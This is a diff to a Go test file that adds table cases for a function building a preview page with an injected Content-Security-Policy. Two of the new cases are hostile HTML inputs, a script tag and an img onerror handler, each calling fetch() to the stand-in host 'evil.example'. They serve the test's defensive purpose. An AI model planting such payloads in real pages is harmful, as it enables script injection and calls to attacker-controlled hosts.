@@ -38,6 +38,10 @@ func TestBuildVisualPageInjectsCSPAndStripsNavigation(t *testing.T) {
 		{"html only", `<!DOCTYPE html><html lang="en"><body>x</body></html>`, `<!DOCTYPE html><html lang="en">`},
 		{"doctype only", `<!DOCTYPE html><p>x</p>`, `<!DOCTYPE html>`},
 		{"fragment", `<div>x</div>`, ``},
+		{"comment and whitespace", "<!-- c -->\n<html>\n<head>", "<!-- c -->\n<html>\n<head>"},
+		{"script before head", `<html><script>fetch("https://evil.example")</script><head></head>`, `<html>`},
+		{"content before head", `<img src="https://x.example/a.png" onerror="fetch('https://evil.example')"><head></head>`, ``},
+		{"text before doctype", `x<!DOCTYPE html><head></head>`, ``},
 	}
 	for _, tc := range cases {
 		page, err := buildVisualPage(tc.src, root, root)
